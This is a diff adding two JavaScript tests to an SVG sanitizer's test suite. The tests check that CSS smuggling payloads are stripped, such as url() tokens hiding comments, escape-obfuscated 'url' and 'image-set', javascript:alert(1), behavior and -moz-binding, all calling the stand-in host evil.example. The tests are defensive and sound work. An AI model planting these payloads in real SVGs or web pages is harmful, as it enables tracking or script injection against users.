@@ -870,3 +870,74 @@ test('P2-3: trailing backslashes in inline style values cannot swallow following
   assert.equal(closerOut.includes('url('), false);
   assert.deepEqual(parseEmittedStyle(emittedStyleText(closerOut)), [{ prop: 'color', value: 'red' }]);
 });
+
+test('R3-P1-1: comments inside unquoted url( tokens are literal URL text and drop the style element', () => {
+  const doc = makeDoc();
+  const bs = String.fromCharCode(92);
+  const payloads = [
+    'rect { stroke: url(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: url(/*); background-image: url(https://evil.example/a.png); } */#x); }',
+    '.a { fill: url(/*); background-image: url(javascript:alert(1)); } */#x); }',
+    '.a { fill: url(/*); behavior: url(https://evil.example/x.htc); } */#x); }',
+    '.a { fill: url(/*); -moz-binding: url(https://evil.example/x.xml#x); } */#x); }',
+    '.a { fill: u' + bs + '72l(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: ' + bs + '75rl(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: ' + bs + '75 rl(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: ' + bs + '000075rl(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: ' + bs + '75' + bs + '72' + bs + '6c(/*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+    '.a { fill: url( /*); cursor: url(https://evil.example/c.png), auto; } */#x); }',
+  ];
+  for (const css of payloads) {
+    const svg = parseSvg(
+      doc,
+      `<svg viewBox="0 0 24 24"><style>${css}</style><rect width="10" height="10"/></svg>`,
+    );
+    const out = serializeSvgNode(svg);
+    assert.doesNotMatch(out, /<style|evil\.example|javascript:|behavior|-moz-binding/i, css);
+    assert.match(out, /<rect width="10" height="10"\/>/, css);
+  }
+  const safe = parseSvg(
+    doc,
+    '<svg viewBox="0 0 24 24"><style>.a { fill: url(#ok); } /* url(https://evil.example/x) */</style>'
+    + '<path d="M0 0"/></svg>',
+  );
+  const safeOut = serializeSvgNode(safe);
+  assert.match(safeOut, /<style>\.a \{ fill: url\(#ok\); \} \/\* url\(https:\/\/evil\.example\/x\) \*\/<\/style>/);
+});
+
+test('R3-P1-2: generic presentation attributes reject external resource functions while safe values survive', () => {
+  const doc = makeDoc();
+  const bs = String.fromCharCode(92);
+  const payloads = [
+    ["cursor", "image-set('https://evil.example/cursor.png' 1x, 'https://evil.example/c2.png' 2x)"],
+    ["cursor", "-webkit-image-set('https://evil.example/cursor.png' 1x)"],
+    ["cursor", '-webkit-image-set(url(https://evil.example/cursor.png) 1x), auto'],
+    ["cursor", "image-set(type('image/png') 'https://evil.example/a.png' 1x)"],
+    ["filter", "image-set('https://evil.example/a.png' 1x)"],
+    ["mask", "image-set('https://evil.example/a.png' 1x)"],
+    ["mask-image", "image-set('https://evil.example/a.png' 1x)"],
+    ["cursor", "im" + bs + "61 ge-set('https://evil.example/a.png' 1x)"],
+  ];
+  const rects = payloads.map(([name, value]) => `<rect width="3" ${name}="${value}"/>`).join('');
+  const svg = parseSvg(doc, `<svg viewBox="0 0 24 24">${rects}</svg>`);
+  const out = serializeSvgNode(svg);
+  assert.doesNotMatch(out, /evil\.example|image-set|image\(/i);
+  assert.equal((out.match(/<rect width="3"\/>/g) || []).length, payloads.length);
+
+  const safe = parseSvg(
+    doc,
+    '<svg viewBox="0 0 24 24">'
+    + '<rect width="3" cursor="url(#frag), auto"/>'
+    + '<rect width="3" cursor="image-set(\'#grad\' 1x), auto"/>'
+    + '<rect width="3" cursor="pointer"/>'
+    + '<rect width="3" marker-start="url(#arrow)" marker-mid="url(#dot)" marker-end="url(#arrow2)"/>'
+    + '<rect width="3" filter="url(#blur)" mask="url(#mask)" data-kind="icon" aria-label="ok"/>'
+    + '</svg>',
+  );
+  const safeOut = serializeSvgNode(safe);
+  assert.match(safeOut, /cursor="url\(#frag\), auto"/);
+  assert.match(safeOut, /cursor="image-set\('#grad' 1x\), auto"/);
+  assert.match(safeOut, /cursor="pointer"/);
+  assert.match(safeOut, /marker-start="url\(#arrow\)" marker-mid="url\(#dot\)" marker-end="url\(#arrow2\)"/);
+  assert.match(safeOut, /filter="url\(#blur\)" mask="url\(#mask\)" data-kind="icon" aria-label="ok"/);
+});
